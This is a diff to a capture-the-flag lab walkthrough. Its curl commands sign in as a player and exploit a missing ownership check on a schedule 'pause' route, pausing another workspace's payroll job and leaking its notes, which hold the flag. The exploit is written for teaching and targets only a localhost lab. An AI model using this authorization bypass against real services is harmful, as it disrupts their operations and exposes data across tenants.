@@ -72,6 +72,8 @@ def run_schedule_now(ws: str, pipeline_id: str, schedule_id: str, p: Principal =
 
 ## Normal behaviour
 
+### Find the payroll schedule
+
 The public status page lists every schedule, with its id, so customers can see what is running:
 
 ```bash
@@ -84,14 +86,26 @@ curl -s "$PIPELYN/api/v1/status" | jq -c '.schedules[]'
 {"id":"sch_884500f0e040","pipeline":"campaign-weekly","workspace":"marketing","cron":"0 6 * * 1","status":"active","last_run":"2026-12-16T06:00:00Z"}
 ```
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### Try to pause it through HR
 
 Mila has no access to HR, and pausing through HR is refused:
 
@@ -103,6 +117,8 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/hr/pipelines/x/schedules/$SCHED/paus
 ```text
 {"detail":"not a member of this workspace"}
 ```
+
+### Try to run it through her own pipeline
 
 Mila is a Builder in Marketing, so she may pause Marketing's schedules. "Run now" through her own
 pipeline does not find the payroll schedule:
@@ -119,7 +135,9 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$
 
 ## Exploit
 
-Pause through her own pipeline instead:
+### Pause it through her own pipeline
+
+The pause route does not make that check. Send the same schedule id to it:
 
 ```bash
 curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/pause" \
@@ -139,7 +157,11 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$
 ```
 
 Payroll is paused, and the response carries the schedule's notes, which the status page leaves
-out. The status page now shows it too:
+out. The change reference in them is the flag.
+
+### Check the status page
+
+See that it really happened, on the page customers read:
 
 ```bash
 curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "payroll") | .status'
@@ -149,7 +171,9 @@ curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "pa
 paused
 ```
 
-Put it back, the way a careful tester would:
+### Put it back
+
+Resume the schedule, the way a careful tester would:
 
 ```bash
 curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/resume" \
